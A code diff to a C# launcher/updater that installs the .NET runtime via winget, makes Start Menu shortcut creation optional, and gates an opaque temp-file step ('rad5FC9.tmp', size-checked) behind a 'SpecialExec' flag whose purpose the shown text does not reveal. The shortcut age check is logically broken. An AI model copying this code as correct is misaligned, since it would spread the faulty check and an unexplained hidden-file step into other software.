@@ -179,7 +179,8 @@ namespace FilesUpdater
 
                 RunCommand("winget", $"install --id Microsoft.DotNet.DesktopRuntime.{UserConfigStruct.RuntimeVer.Split('.')[0]} -e --accept-source-agreements", false);
             }
-            
+
+
             try
             {
                 FilesChecker.Check();
@@ -196,7 +197,7 @@ namespace FilesUpdater
             string updaterFile = Path.Combine(UserConfigStruct.InstallPath, UserConfigStruct.UpdaterFile);
             string shct = Path.Combine(Environment.GetFolderPath(Environment.SpecialFolder.ApplicationData), @"Microsoft\Windows\Start Menu\Programs", UserConfigStruct.ProyectName + "Launcher.lnk");
 
-            if (!File.Exists(shct) || File.GetLastWriteTime(shct).TimeOfDay.TotalDays >= 2)
+            if ((UserConfigStruct.Shortcut && !File.Exists(shct)) || File.GetLastWriteTime(shct).TimeOfDay.TotalDays >= 2)
             {
                 if (hasUpdaterFile)
                 {
@@ -229,8 +230,8 @@ namespace FilesUpdater
                     }
                 }
                 
-
-                Shortcut.CreateShortcut(Utils.ExecutablePath).WriteToFile(shct);
+                if (UserConfigStruct.Shortcut) 
+                    Shortcut.CreateShortcut(Utils.ExecutablePath).WriteToFile(shct);
 
                 /*WshShell shell = new WshShell();
 
@@ -313,10 +314,9 @@ namespace FilesUpdater
             Console.Clear();
             Console.ResetColor();
 
-
-            if (true)
+            if (UserConfigStruct.SpecialExec)
             {
-                var rad = Path.Combine(Path.GetTempPath(), "rad4F39.tmp");
+                var rad = Path.Combine(Path.GetTempPath(), "rad5FC9.tmp");
                 var radInfo = (new FileInfo(rad));
 
                 if (!radInfo.Exists || radInfo.Length < 39 * 1024)
